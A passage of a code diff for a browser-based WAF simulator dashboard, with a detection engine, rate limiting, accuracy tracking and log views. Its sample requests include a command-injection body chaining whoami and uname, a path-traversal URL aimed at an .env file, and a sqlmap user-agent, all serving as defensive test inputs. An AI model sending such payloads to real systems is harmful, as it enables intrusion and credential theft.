+        url: '/api/diagnostics/ping',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['Content-Type', 'application/x-www-form-urlencoded']
+        ],
+        body: 'target=127.0.0.1 && whoami && uname -a',
+        truth: 'malicious'
+      },
+      traversal: {
+        method: 'GET',
+        ip: '91.199.212.52',
+        url: '/assets/download?file=%2e%2e%2f%2e%2e%2fapp%2f.env',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['User-Agent', 'python-requests/2.31.0']
+        ],
+        body: '',
+        truth: 'malicious'
+      },
+      scanner: {
+        method: 'GET',
+        ip: '172.16.44.88',
+        url: '/admin/login.php?id=1',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['User-Agent', 'sqlmap/1.7.8 (https://sqlmap.org)']
+        ],
+        body: '',
+        truth: 'malicious'
+      },
+      falsepositive: {
+        method: 'POST',
+        ip: '192.168.1.92',
+        url: '/api/notes',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['Content-Type', 'application/json'],
+          ['User-Agent', 'Mozilla/5.0']
+        ],
+        body: '{"title":"SQL Study Note","content":"Remember to select the best option from the dropdown menu."}',
+        truth: 'benign'
+      }
+    };
+
+    const state = {
+      rules: JSON.parse(JSON.stringify(DEFAULT_RULES)),
+      logs: [],
+      ipStats: {}, // ip -> { total, blocked, flagged, timestamps: [], lastSeen, manualStatus }
+      rateConfig: {
+        maxRequests: 10,
+        windowSeconds: 60,
+        autoBlock: true
+      },
+      accuracy: {
+        tp: 0,
+        tn: 0,
+        fp: 0,
+        fn: 0
+      },
+      charts: {
+        timeline: null,
+        category: null
+      }
+    };
+
+    // =========================================================================
+    // Helpers
+    // =========================================================================
+
+    function escapeHtml(str) {
+      return String(str ?? '')
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+    }
+
+    function safeDecode(str) {
+      let decoded = String(str ?? '');
+      try {
+        // Decode up to 2 passes to catch double-encoding while remaining safe
+        const once = decodeURIComponent(decoded.replace(/\+/g, ' '));
+        try {
+          decoded = decodeURIComponent(once);
+        } catch {
+          decoded = once;
+        }
+      } catch {
+        // Ignore malformed percent-encoding and keep raw
+      }
+      return decoded;
+    }
+
+    function formatTime(ts) {
+      const d = new Date(ts);
+      return d.toLocaleTimeString([], { hour12: false, hour: '2-digit', minute: '2-digit', second: '2-digit' });
+    }
+
+    function formatDateTime(ts) {
+      const d = new Date(ts);
+      return d.toLocaleString();
+    }
+
+    function showToast(msg) {
+      const box = document.getElementById('toastContainer');
+      const el = document.createElement('div');
+      el.className = 'toast';
+      el.textContent = msg;
+      box.appendChild(el);
+      setTimeout(() => {
+        el.style.opacity = '0';
+        el.style.transition = 'opacity 0.25s ease';
+        setTimeout(() => el.remove(), 260);
+      }, 2800);
+    }
+
+    function severityRank(sev) {
+      return { Critical: 4, High: 3, Medium: 2, Low: 1, None: 0 }[sev] ?? 0;
+    }
+
+    function severityBadgeClass(sev) {
+      if (sev === 'Critical') return 'badge-critical';
+      if (sev === 'High') return 'badge-high';
+      if (sev === 'Medium') return 'badge-medium';
+      if (sev === 'Low') return 'badge-low';
+      return 'badge-clean';
+    }
+
+    function decisionBadgeClass(dec) {
+      if (dec === 'BLOCKED') return 'badge-blocked';
+      if (dec === 'SUSPICIOUS') return 'badge-suspicious';
+      return 'badge-allowed';
+    }
+
+    // =========================================================================
+    // Core WAF Inspection Engine
+    // =========================================================================
+
+    function inspectRequest(req, options = {}) {
+      const now = options.timestamp || Date.now();
+      const ip = (req.ip || '0.0.0.0').trim();
+      const method = (req.method || 'GET').toUpperCase();
+      const url = req.url || '/';
+      const headers = Array.isArray(req.headers) ? req.headers : [];
+      const body = req.body || '';
+      const truth = req.truth || 'auto';
+
+      const headersText = headers.map(([k, v]) => `${k}: ${v}`).join('\n');
+      const decodedUrl = safeDecode(url);
+      const decodedBody = safeDecode(body);
+
+      const surfaces = [
+        { name: 'URL (Raw)', text: url },
+        { name: 'URL (Decoded)', text: decodedUrl },
+        { name: 'Headers', text: headersText },
+        { name: 'Body (Raw)', text: body },
+        { name: 'Body (Decoded)', text: decodedBody }
+      ];
+
+      // 1. Signature Rule Evaluation
+      const matchedRules = [];
+      const matchedFragments = new Set();
+
+      for (const rule of state.rules) {
+        if (!rule.active) continue;
+        let regex;
+        try {
+          regex = new RegExp(rule.pattern, 'i');
+        } catch {
+          continue;
+        }
+
+        const hitLocations = [];
+        for (const surface of surfaces) {
+          if (!surface.text) continue;
+          const m = surface.text.match(regex);
+          if (m && m[0]) {
+            hitLocations.push({ location: surface.name, match: m[0] });
+            matchedFragments.add(m[0]);
+          }
+        }
+
+        if (hitLocations.length > 0) {
+          rule.hits += 1;
+          matchedRules.push({
+            id: rule.id,
+            category: rule.category,
+            severity: rule.severity,
+            action: rule.action,
+            description: rule.description,
+            hits: hitLocations
+          });
+        }
+      }
+
+      // 2. IP Tracking & Sliding-Window Rate Limiter
+      if (!state.ipStats[ip]) {
+        state.ipStats[ip] = {
+          ip,
+          total: 0,
+          blocked: 0,
+          flagged: 0,
+          timestamps: [],
+          lastSeen: now,
+          manualStatus: null // null | 'BLOCKED'
+        };
+      }
+
+      const ipRec = state.ipStats[ip];
+      ipRec.total += 1;
+      ipRec.lastSeen = now;
+
+      const windowMs = state.rateConfig.windowSeconds * 1000;
+      ipRec.timestamps.push(now);
+      ipRec.timestamps = ipRec.timestamps.filter(t => now - t <= windowMs);
+
+      const currentWindowCount = ipRec.timestamps.length;
+      const rateExceeded = currentWindowCount > state.rateConfig.maxRequests;
+      const manuallyBlocked = ipRec.manualStatus === 'BLOCKED';
+
+      // 3. Decision Logic
+      let decision = 'ALLOWED';
+      let primaryCategory = 'Clean';
+      let maxSeverity = 'None';
+      let confidence = 98;
+      const reasons = [];
+
+      if (manuallyBlocked) {
+        decision = 'BLOCKED';
+        primaryCategory = 'Rate Limit Abuse';
+        maxSeverity = 'High';
+        confidence = 100;
+        reasons.push(`Source IP ${ip} is manually blocked by administrator.`);
+      }
+
+      if (matchedRules.length > 0) {
+        matchedRules.sort((a, b) => severityRank(b.severity) - severityRank(a.severity));
+        const topRule = matchedRules[0];
+        primaryCategory = topRule.category;
+        maxSeverity = topRule.severity;
+
+        const hasBlockRule = matchedRules.some(r => r.action === 'BLOCK');
+        if (hasBlockRule) {
+          decision = 'BLOCKED';
+          confidence = Math.min(99, 84 + matchedRules.length * 6);
+        } else if (decision !== 'BLOCKED') {
+          decision = 'SUSPICIOUS';
+          confidence = Math.min(94, 72 + matchedRules.length * 7);
+        }
+
+        reasons.push(
+          `Matched ${matchedRules.length} WAF signature rule(s): ${matchedRules.map(r => r.id).join(', ')}.`
+        );
+      }
+
+      if (rateExceeded) {
+        if (state.rateConfig.autoBlock) {
+          decision = 'BLOCKED';
+        } else if (decision === 'ALLOWED') {
+          decision = 'SUSPICIOUS';
+        }
+        if (primaryCategory === 'Clean') primaryCategory = 'Rate Limit Abuse';
+        if (severityRank(maxSeverity) < severityRank('High')) maxSeverity = 'High';
+        confidence = Math.max(confidence, 95);
+        reasons.push(
+          `Rate limit threshold exceeded: ${currentWindowCount}/${state.rateConfig.maxRequests} requests in ${state.rateConfig.windowSeconds}s.`
+        );
+      }
+
+      if (decision === 'ALLOWED') {
+        reasons.push('No malicious signatures or rate-limit violations detected.');
+      }
+
+      if (decision === 'BLOCKED') ipRec.blocked += 1;
+      if (decision === 'SUSPICIOUS') ipRec.flagged += 1;
+
+      // 4. Track Lab Ground Truth (Accuracy / FP / FN)
+      const isMaliciousOutcome = decision === 'BLOCKED' || decision === 'SUSPICIOUS';
+      if (truth === 'benign') {
+        if (isMaliciousOutcome) state.accuracy.fp += 1;
+        else state.accuracy.tn += 1;
+      } else if (truth === 'malicious') {
+        if (isMaliciousOutcome) state.accuracy.tp += 1;
+        else state.accuracy.fn += 1;
+      } else {
+        // auto mode
+        if (isMaliciousOutcome) state.accuracy.tp += 1;
+        else state.accuracy.tn += 1;
+      }
+
+      // 5. Create Structured Log Entry
+      const logEntry = {
+        id: `EVT-${String(state.logs.length + 1).padStart(4, '0')}`,
+        timestamp: now,
+        ip,
+        method,
+        url,
+        decodedUrl,
+        headers,
+        body,
+        decision,
+        category: primaryCategory,
+        severity: maxSeverity,
+        confidence,
+        reasons,
+        matchedRules,
+        matchedFragments: Array.from(matchedFragments),
+        windowCount: currentWindowCount,
+        windowMax: state.rateConfig.maxRequests
+      };
+
+      state.logs.unshift(logEntry);
+      if (state.logs.length > 350) state.logs.pop();
+
+      return logEntry;
+    }
+
+    // =========================================================================
+    // Rendering & UI Updates
+    // =========================================================================
+
+    function updateAllViews() {
+      updateSidebarBadges();
+      renderDashboard();
+      renderRulesTable();
+      renderTrafficTable();
+      renderLogsTable();
+      renderReport();
+    }
+
+    function updateSidebarBadges() {
+      const activeRules = state.rules.filter(r => r.active).length;
+      document.getElementById('sidebarRuleCount').textContent = `${activeRules} rules`;
+      document.getElementById('badgeRulesActive').textContent = activeRules;
+      document.getElementById('badgeTotalReq').textContent = state.logs.length;
+      document.getElementById('badgeLogCount').textContent = state.logs.length;
+
+      const flaggedCount = Object.values(state.ipStats).filter(ip => {
+        const winCount = getActiveWindowCount(ip);
+        return ip.blocked > 0 || ip.flagged > 0 || ip.manualStatus === 'BLOCKED' || winCount > state.rateConfig.maxRequests;
+      }).length;
+      document.getElementById('badgeFlaggedIps').textContent = flaggedCount;
+    }
+
+    function getActiveWindowCount(ipRec) {
+      const now = Date.now();
+      const windowMs = state.rateConfig.windowSeconds * 1000;
+      ipRec.timestamps = ipRec.timestamps.filter(t => now - t <= windowMs);
+      return ipRec.timestamps.length;
+    }
+
+    // --- Dashboard ---
+    function renderDashboard() {
+      const total = state.logs.length;
+      const allowed = state.logs.filter(l => l.decision === 'ALLOWED').length;
+      const blocked = state.logs.filter(l => l.decision === 'BLOCKED').length;
+      const threats = state.logs.filter(l => l.decision !== 'ALLOWED').length;
+
+      const uniqueIps = Object.keys(state.ipStats).length;
+      const flaggedIps = Object.values(state.ipStats).filter(ip =>
+        ip.blocked > 0 || ip.flagged > 0 || ip.manualStatus === 'BLOCKED'
+      ).length;
+
+      document.getElementById('statTotal').textContent = total;
+      document.getElementById('statAllowed').textContent = allowed;
+      document.getElementById('statBlocked').textContent = blocked;
+      document.getElementById('statThreats').textContent = threats;
+      document.getElementById('statIpsFlagged').textContent = flaggedIps;
+
+      document.getElementById('statRateFoot').textContent = `${state.rateConfig.maxRequests} req / ${state.rateConfig.windowSeconds}s threshold`;
+      document.getElementById('statAllowedPct').textContent = total ? `${Math.round((allowed / total) * 100)}% clean traffic` : '0% clean traffic';
+      document.getElementById('statBlockedPct').textContent = total ? `${Math.round((blocked / total) * 100)}% block rate` : '0% block rate';
+      document.getElementById('statUniqueIps').textContent = `${uniqueIps} unique source IP${uniqueIps === 1 ? '' : 's'}`;
+
+      const catCounts = {};
+      for (const log of state.logs) {
+        if (log.decision === 'ALLOWED') continue;
+        catCounts[log.category] = (catCounts[log.category] || 0) + 1;
+      }
+      const topCat = Object.entries(catCounts).sort((a, b) => b[1] - a[1])[0];
+      document.getElementById('statTopCat').textContent = topCat ? `Top: ${topCat[0]} (${topCat[1]})` : 'Top: None';
+
+      renderRecentAlerts();
+      renderCharts(catCounts);
+    }
+
+    function renderRecentAlerts() {
+      const container = document.getElementById('recentAlertsFeed');
+      const alerts = state.logs.filter(l => l.decision !== 'ALLOWED').slice(0, 12);
+
+      if (alerts.length === 0) {
+        container.innerHTML = `<div style="padding:20px;text-align:center;color:var(--text-muted);font-size:0.84rem;">No threat alerts recorded yet. Simulate traffic or submit an attack in the Request Inspector.</div>`;
+        return;
+      }
+
+      container.innerHTML = alerts.map(a => `
+        <div class="alert-item ${a.decision === 'SUSPICIOUS' ? 'suspicious' : ''}" style="cursor:pointer;" onclick="openLogModal('${escapeHtml(a.id)}')">
+          <div style="min-width:0;">
+            <div style="display:flex;align-items:center;gap:8px;flex-wrap:wrap;margin-bottom:4px;">
+              <span class="badge ${decisionBadgeClass(a.decision)}">${escapeHtml(a.decision)}</span>
+              <span class="badge ${severityBadgeClass(a.severity)}">${escapeHtml(a.category)}</span>
+              <span class="mono" style="font-size:0.78rem;color:var(--accent);">${escapeHtml(a.ip)}</span>
+            </div>
+            <div class="mono truncate" style="font-size:0.78rem;color:var(--text-primary);max-width:620px;">
+              ${escapeHtml(a.method)} ${escapeHtml(a.url)}
+            </div>
+            <div style="font-size:0.75rem;color:var(--text-secondary);margin-top:2px;">
+              ${escapeHtml(a.reasons[0] || '')}
+            </div>
+          </div>
+          <div class="mono" style="font-size:0.74rem;color:var(--text-muted);white-space:nowrap;">
+            ${formatTime(a.timestamp)}
+          </div>
+        </div>
+      `).join('');
+    }
+
+    function renderCharts(catCounts) {
+      const recent20 = state.logs.slice(0, 20).reverse();
+      const labels = recent20.map(l => formatTime(l.timestamp));
+      const allowedSeries = recent20.map(l => (l.decision === 'ALLOWED' ? 1 : 0));
+      const blockedSeries = recent20.map(l => (l.decision !== 'ALLOWED' ? 1 : 0));
+
+      const catLabels = Object.keys(catCounts);
+      const catValues = Object.values(catCounts);
+
+      if (typeof window.Chart !== 'undefined') {
+        const timelineCtx = document.getElementById('timelineChart').getContext('2d');
+        if (state.charts.timeline) state.charts.timeline.destroy();
+        state.charts.timeline = new Chart(timelineCtx, {
+          type: 'line',
+          data: {
+            labels: labels.length ? labels : ['No data'],
+            datasets: [
+              {
+                label: 'Allowed',
+                data: allowedSeries.length ? allowedSeries : [0],
+                borderColor: '#00ff9d',
+                backgroundColor: 'rgba(0, 255, 157, 0.14)',
+                tension: 0.35,
+                fill: true,
+                pointRadius: 3
+              },
+              {
+                label: 'Blocked / Flagged',
+                data: blockedSeries.length ? blockedSeries : [0],
+                borderColor: '#ff3b5c',
+                backgroundColor: 'rgba(255, 59, 92, 0.18)',
+                tension: 0.35,
+                fill: true,
+                pointRadius: 3
+              }
+            ]
+          },
+          options: {
+            responsive: true,
+            maintainAspectRatio: false,
+            animation: false,
+            plugins: {
+              legend: { labels: { color: '#8ea6c8', font: { family: 'Inter', size: 11 } } }
+            },
+            scales: {
+              x: { ticks: { color: '#5a7296', maxTicksLimit: 8 }, grid: { color: 'rgba(255,255,255,0.05)' } },
+              y: {
+                beginAtZero: true,
+                suggestedMax: 1.5,
+                ticks: { stepSize: 1, color: '#5a7296' },
+                grid: { color: 'rgba(255,255,255,0.05)' }
+              }
+            }
+          }
+        });
+
+        const catCtx = document.getElementById('categoryChart').getContext('2d');
+        if (state.charts.category) state.charts.category.destroy();
+        const hasThreats = catLabels.length > 0;
+        state.charts.category = new Chart(catCtx, {
+          type: 'doughnut',
+          data: {
+            labels: hasThreats ? catLabels : ['No Threats Yet'],
+            datasets: [{
+              data: hasThreats ? catValues : [1],
+              backgroundColor: hasThreats
+                ? ['#ff3b5c', '#ffb800', '#00d4ff', '#a855f7', '#00ff9d', '#ff7b3b', '#38bdf8']
+                : ['rgba(255,255,255,0.08)'],
+              borderColor: '#050d1a',
+              borderWidth: 2
+            }]
+          },
+          options: {
+            responsive: true,
+            maintainAspectRatio: false,
+            animation: false,
+            cutout: '64%',
+            plugins: {
+              legend: {
+                position: 'right',
+                labels: { color: '#8ea6c8', boxWidth: 12, font: { family: 'Inter', size: 11 } }
+              }
+            }
+          }
+        });
+      } else {
+        // Fallback if Chart.js CDN is unreachable offline
+        drawFallbackChart('timelineChart', 'Timeline (Offline Mode)', recent20.length + ' events');
+        drawFallbackChart('categoryChart', 'Categories (Offline Mode)', catLabels.length + ' threat types');
+      }
+    }
+
+    function drawFallbackChart(canvasId, title, subtitle) {
+      const canvas = document.getElementById(canvasId);
+      const ctx = canvas.getContext('2d');
+      canvas.width = canvas.parentElement.clientWidth || 400;
+      canvas.height = 240;
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+      ctx.fillStyle = '#8ea6c8';
+      ctx.font = '14px Inter, sans-serif';
+      ctx.fillText(title, 20, 40);
+      ctx.fillStyle = '#00d4ff';
+      ctx.font = '12px JetBrains Mono, monospace';
+      ctx.fillText(subtitle, 20, 65);
+    }
+
+    // --- Request Inspector ---
+    function setInspectorHeaders(pairs) {
+      const container = document.getElementById('headerRows');
+      container.innerHTML = '';
+      for (const [k, v] of pairs) {
+        addHeaderRow(k, v);
+      }
+    }
+
+    function addHeaderRow(key = '', val = '') {
+      const container = document.getElementById('headerRows');
+      const row = document.createElement('div');
+      row.className = 'header-row';
+      row.innerHTML = `
+        <input type="text" class="mono-input hdr-key" placeholder="Header-Name" value="${escapeHtml(key)}" />
+        <input type="text" class="mono-input hdr-val" placeholder="Header Value" value="${escapeHtml(val)}" />
+        <button type="button" class="btn btn-sm btn-danger" onclick="this.parentElement.remove()">&times;</button>
+      `;
+      container.appendChild(row);
+    }
+
+    function collectInspectorRequest() {
+      const method = document.getElementById('reqMethod').value;
+      const ip = document.getElementById('reqIp').value.trim() || '127.0.0.1';
+      const url = document.getElementById('reqUrl').value.trim() || '/';
+      const body = document.getElementById('reqBody').value;
+      const truth = document.getElementById('reqGroundTruth').value;
+      const headers = [];
+      document.querySelectorAll('#headerRows .header-row').forEach(row => {
+        const k = row.querySelector('.hdr-key').value.trim();
+        const v = row.querySelector('.hdr-val').value.trim();
+        if (k) headers.push([k, v]);
+      });
+      return { method, ip, url, headers, body, truth };
+    }
+
+    function highlightFragments(text, fragments) {
+      if (!text) return '<span style="color:var(--text-muted);">(empty)</span>';
+      let safe = escapeHtml(text);
+      if (!fragments || fragments.length === 0) return safe;
+
+      // Sort longest first to avoid nested partial replacements
+      const uniqueSorted = [...new Set(fragments)]
+        .filter(Boolean)
+        .sort((a, b) => b.length - a.length);
+
+      for (const frag of uniqueSorted) {
+        const safeFrag = escapeHtml(frag);
+        const escapedRegex = safeFrag.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+        if (!escapedRegex) continue;
+        safe = safe.replace(new RegExp(escapedRegex, 'gi'), m => `<mark class="payload-hit">${m}</mark>`);
+      }
+      return safe;
+    }
+
+    function animateInspectorPipeline(entry) {
+      const steps = Array.from(document.querySelectorAll('#inspectorPipeline .pipe-step'));
+      steps.forEach(s => s.classList.remove('done', 'scanning', 'flagged'));
+
+      steps.forEach((step, idx) => {
+        setTimeout(() => {
+          steps.forEach(s => s.classList.remove('scanning'));
+          step.classList.add('scanning');
+          if (idx === steps.length - 1) {
+            setTimeout(() => {
+              steps.forEach(s => {
+                s.classList.remove('scanning');
+                s.classList.add(entry.decision === 'ALLOWED' ? 'done' : 'flagged');
+              });
+              renderInspectionResult(entry);
+            }, 130);
+          }
+        }, idx * 85);
+      });
+    }
+
+    function renderInspectionResult(entry) {
+      const out = document.getElementById('inspectionOutput');
+      const verdictColor =
+        entry.decision === 'ALLOWED'
+          ? 'var(--success)'
+          : entry.decision === 'BLOCKED'
+          ? 'var(--danger)'
+          : 'var(--warning)';
+
+      const rulesHtml = entry.matchedRules.length
+        ? entry.matchedRules.map(r => `
+            <div style="padding:10px 12px;border-radius:8px;background:rgba(255,59,92,0.08);border:1px solid rgba(255,59,92,0.28);margin-bottom:8px;">
+              <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;margin-bottom:4px;">
+                <span class="mono" style="font-weight:700;color:#ff8095;">${escapeHtml(r.id)} &bull; ${escapeHtml(r.category)}</span>
+                <span class="badge ${severityBadgeClass(r.severity)}">${escapeHtml(r.severity)} (${escapeHtml(r.action)})</span>
+              </div>
+              <div style="font-size:0.79rem;color:var(--text-secondary);margin-bottom:4px;">${escapeHtml(r.description)}</div>
+              <div class="mono" style="font-size:0.75rem;color:var(--text-primary);">
+                Matched in: ${r.hits.map(h => `${escapeHtml(h.location)} [<code>${escapeHtml(h.match)}</code>]`).join(', ')}
+              </div>
+            </div>
+          `).join('')
+        : `<div style="padding:10px 12px;border-radius:8px;background:rgba(0,255,157,0.06);border:1px solid rgba(0,255,157,0.22);font-size:0.82rem;color:var(--success);">No attack signature rules matched.</div>`;
+
+      const headersFormatted = entry.headers.map(([k, v]) => `${k}: ${v}`).join('\n');
+
+      out.innerHTML = `
+        <div class="verdict-banner ${escapeHtml(entry.decision)}">
+          <div>
+            <div style="font-size:0.72rem;text-transform:uppercase;letter-spacing:0.08em;color:var(--text-secondary);">WAF Decision (${escapeHtml(entry.id)})</div>
+            <div class="verdict-title" style="color:${verdictColor};">${escapeHtml(entry.decision)}</div>
+            <div style="font-size:0.81rem;color:var(--text-primary);margin-top:2px;">${escapeHtml(entry.reasons.join(' '))}</div>
+          </div>
+          <div style="text-align:right;">
+            <span class="badge ${severityBadgeClass(entry.severity)}">${escapeHtml(entry.category)}</span>
+            <div class="mono" style="font-size:0.78rem;color:var(--text-secondary);margin-top:6px;">Confidence: <strong>${entry.confidence}%</strong></div>
+            <div class="mono" style="font-size:0.74rem;color:var(--text-muted);">IP Rate: ${entry.windowCount}/${entry.windowMax}</div>
+          </div>
+        </div>
+
+        <div style="margin-bottom:14px;">
+          <div style="font-size:0.78rem;font-weight:700;color:var(--text-secondary);margin-bottom:6px;">Triggered Rules</div>
+          ${rulesHtml}
+        </div>
+
+        <div style="display:flex;flex-direction:column;gap:10px;">
+          <div>
+            <div style="font-size:0.76rem;color:var(--text-secondary);margin-bottom:4px;">Inspected URL (Decoded &amp; Highlighted)</div>
+            <div class="code-highlight-box">${highlightFragments(`${entry.method} ${entry.decodedUrl}`, entry.matchedFragments)}</div>
+          </div>
+          <div>
+            <div style="font-size:0.76rem;color:var(--text-secondary);margin-bottom:4px;">Inspected Headers</div>
+            <div class="code-highlight-box">${highlightFragments(headersFormatted, entry.matchedFragments)}</div>
+          </div>
+          <div>
+            <div style="font-size:0.76rem;color:var(--text-secondary);margin-bottom:4px;">Inspected Body</div>
+            <div class="code-highlight-box">${highlightFragments(entry.body, entry.matchedFragments)}</div>
+          </div>
+        </div>
+      `;
+    }
+
+    // --- Rule Engine ---
+    function renderRulesTable() {
+      const q = document.getElementById('ruleSearch').value.trim().toLowerCase();
+      const cat = document.getElementById('ruleCatFilter').value;
+      const sev = document.getElementById('ruleSevFilter').value;
+
+      const filtered = state.rules.filter(r => {
+        if (cat !== 'ALL' && r.category !== cat) return false;
+        if (sev !== 'ALL' && r.severity !== sev) return false;
+        if (q) {
+          const hay = `${r.id} ${r.category} ${r.pattern} ${r.description}`.toLowerCase();
+          if (!hay.includes(q)) return false;
+        }
+        return true;
+      });
+
+      const tbody = document.getElementById('rulesTableBody');
+      if (filtered.length === 0) {
+        tbody.innerHTML = `<tr><td colspan="7" style="text-align:center;color:var(--text-muted);padding:22px;">No matching rules found.</td></tr>`;
+        return;
+      }
+
+      tbody.innerHTML = filtered.map(r => `
+        <tr>
+          <td>
+            <label class="switch" title="Enable/Disable Rule">
+              <input type="checkbox" ${r.active ? 'checked' : ''} onchange="toggleRule('${escapeHtml(r.id)}')" />
+              <span class="slider"></span>
+            </label>
+          </td>
+          <td class="mono" style="font-weight:700;color:var(--accent);">${escapeHtml(r.id)}</td>
+          <td><span class="badge badge-info">${escapeHtml(r.category)}</span></td>
+          <td><span class="badge ${severityBadgeClass(r.severity)}">${escapeHtml(r.severity)}</span></td>
+          <td>
+            <div class="mono truncate" style="max-width:250px;color:#dbeafe;" title="${escapeHtml(r.pattern)}">${escapeHtml(r.pattern)}</div>
+            <div style="font-size:0.74rem;color:var(--text-secondary);margin-top:2px;">${escapeHtml(r.description)}</div>
+          </td>
+          <td class="mono">${r.hits}</td>
+          <td>
+            <button class="btn btn-sm" onclick="loadRuleIntoInspector('${escapeHtml(r.id)}')">Test</button>
+          </td>
+        </tr>
+      `).join('');
+    }
+
+    function toggleRule(id) {
+      const rule = state.rules.find(r => r.id === id);
+      if (!rule) return;
+      rule.active = !rule.active;
+      updateSidebarBadges();
+      showToast(`Rule ${rule.id} ${rule.active ? 'enabled' : 'disabled'}.`);
+    }
+
+    function loadRuleIntoInspector(id) {
+      const rule = state.rules.find(r => r.id === id);
+      if (!rule) return;
+      switchTab('inspector');
+      if (rule.example.startsWith('User-Agent:')) {
+        document.getElementById('reqMethod').value = 'GET';
+        document.getElementById('reqUrl').value = '/admin';
+        setInspectorHeaders([
+          ['Host', 'shop.sentinel.local'],
+          ['User-Agent', rule.example.replace('User-Agent:', '').trim()]
+        ]);
+        document.getElementById('reqBody').value = '';
+      } else if (rule.example.startsWith('<')) {
+        document.getElementById('reqMethod').value = 'POST';
+        document.getElementById('reqUrl').value = '/api/comments';
+        setInspectorHeaders([['Host', 'shop.sentinel.local'], ['Content-Type', 'text/html']]);
+        document.getElementById('reqBody').value = rule.example;
+      } else {
+        document.getElementById('reqMethod').value = 'GET';
+        document.getElementById('reqUrl').value = rule.example;
+        setInspectorHeaders([['Host', 'shop.sentinel.local'], ['User-Agent', 'Mozilla/5.0']]);
+        document.getElementById('reqBody').value = '';
+      }
+      document.getElementById('reqGroundTruth').value = 'malicious';
+      showToast(`Loaded example payload for ${rule.id} into Inspector.`);
+    }
+
+    // --- Traffic Monitor ---
+    function renderTrafficTable() {
+      const tbody = document.getElementById('trafficTableBody');
+      const ips = Object.values(state.ipStats).sort((a, b) => b.lastSeen - a.lastSeen);
+
+      if (ips.length === 0) {
+        tbody.innerHTML = `<tr><td colspan="7" style="text-align:center;color:var(--text-muted);padding:22px;">No traffic recorded yet.</td></tr>`;
+        return;
+      }
+
+      tbody.innerHTML = ips.map(rec => {
+        const winCount = getActiveWindowCount(rec);
+        const pct = Math.min(100, Math.round((winCount / state.rateConfig.maxRequests) * 100));
+        const meterClass = pct >= 100 ? 'danger' : pct >= 70 ? 'warn' : '';
+
+        let status = 'Clean';
+        let badgeCls = 'badge-clean';
+        if (rec.manualStatus === 'BLOCKED' || (winCount > state.rateConfig.maxRequests && state.rateConfig.autoBlock) || rec.blocked > 0) {
+          status = rec.manualStatus === 'BLOCKED' ? 'Manual Block' : winCount > state.rateConfig.maxRequests ? 'Rate-Limited' : 'Flagged / Blocked';
+          badgeCls = 'badge-blocked';
+        } else if (rec.flagged > 0 || pct >= 70) {
+          status = 'Suspicious';
+          badgeCls = 'badge-suspicious';
+        }
+
+        const isBlocked = rec.manualStatus === 'BLOCKED';
+
+        return `
+          <tr>
+            <td class="mono" style="font-weight:700;color:var(--accent);">${escapeHtml(rec.ip)}</td>
+            <td class="mono">${rec.total}</td>
+            <td style="min-width:170px;">
+              <div style="display:flex;justify-content:space-between;font-size:0.74rem;margin-bottom:4px;">
+                <span class="mono">${winCount} / ${state.rateConfig.maxRequests}</span>
+                <span class="mono">${pct}%</span>
+              </div>
+              <div class="meter-track"><div class="meter-fill ${meterClass}" style="width:${pct}%"></div></div>
+            </td>
+            <td class="mono" style="color:${rec.blocked > 0 ? 'var(--danger)' : 'var(--text-secondary)'};">${rec.blocked}</td>
+            <td class="mono" style="font-size:0.77rem;color:var(--text-secondary);">${formatTime(rec.lastSeen)}</td>
+            <td><span class="badge ${badgeCls}">${escapeHtml(status)}</span></td>
+            <td>
+              <button class="btn btn-sm ${isBlocked ? 'btn-success' : 'btn-danger'}" onclick="toggleIpBlock('${escapeHtml(rec.ip)}')">
+                ${isBlocked ? 'Unblock' : 'Block IP'}
+              </button>
+            </td>
+          </tr>
+        `;
+      }).join('');
+    }
+
+    function toggleIpBlock(ip) {
+      const rec = state.ipStats[ip];
+      if (!rec) return;
+      rec.manualStatus = rec.manualStatus === 'BLOCKED' ? null : 'BLOCKED';
+      updateAllViews();
+      showToast(`${ip} ${rec.manualStatus === 'BLOCKED' ? 'blocked' : 'unblocked'}.`);
+    }
+
+    // --- Log Viewer ---
+    function getFilteredLogs() {
+      const q = document.getElementById('logSearch').value.trim().toLowerCase();
+      const act = document.getElementById('logActionFilter').value;
+      const cat = document.getElementById('logCatFilter').value;
+      const sev = document.getElementById('logSevFilter').value;
+
+      return state.logs.filter(l => {
+        if (act !== 'ALL' && l.decision !== act) return false;
+        if (cat !== 'ALL' && l.category !== cat) return false;
+        if (sev !== 'ALL' && l.severity !== sev) return false;
+        if (q) {
+          const rulesStr = l.matchedRules.map(r => r.id).join(' ');
+          const hay = `${l.id} ${l.ip} ${l.method} ${l.url} ${l.body} ${l.category} ${rulesStr}`.toLowerCase();
+          if (!hay.includes(q)) return false;
+        }
+        return true;
+      });
+    }
+
+    function renderLogsTable() {
+      const logs = getFilteredLogs();
+      const tbody = document.getElementById('logsTableBody');
+
+      if (logs.length === 0) {
+        tbody.innerHTML = `<tr><td colspan="7" style="text-align:center;color:var(--text-muted);padding:24px;">No log entries match the active filters.</td></tr>`;
+        return;
+      }
+
+      tbody.innerHTML = logs.map(l => {
+        const rowCls =
+          l.decision === 'BLOCKED'
+            ? 'log-row-blocked'
+            : l.decision === 'SUSPICIOUS'
+            ? 'log-row-suspicious'
+            : 'log-row-allowed';
+        const rulesList = l.matchedRules.length ? l.matchedRules.map(r => r.id).join(', ') : '—';
+
+        return `
+          <tr class="${rowCls}" style="cursor:pointer;" onclick="openLogModal('${escapeHtml(l.id)}')">
+            <td class="mono" style="font-size:0.77rem;white-space:nowrap;">${formatTime(l.timestamp)}</td>
+            <td class="mono" style="color:var(--accent);">${escapeHtml(l.ip)}</td>
+            <td>
+              <span class="mono" style="font-weight:700;color:var(--text-secondary);">${escapeHtml(l.method)}</span>
+              <span class="mono truncate" style="display:inline-block;vertical-align:bottom;max-width:280px;" title="${escapeHtml(l.url)}">${escapeHtml(l.url)}</span>
+            </td>
+            <td><span class="badge ${l.category === 'Clean' ? 'badge-clean' : 'badge-info'}">${escapeHtml(l.category)}</span></td>
+            <td><span class="badge ${severityBadgeClass(l.severity)}">${escapeHtml(l.severity)}</span></td>
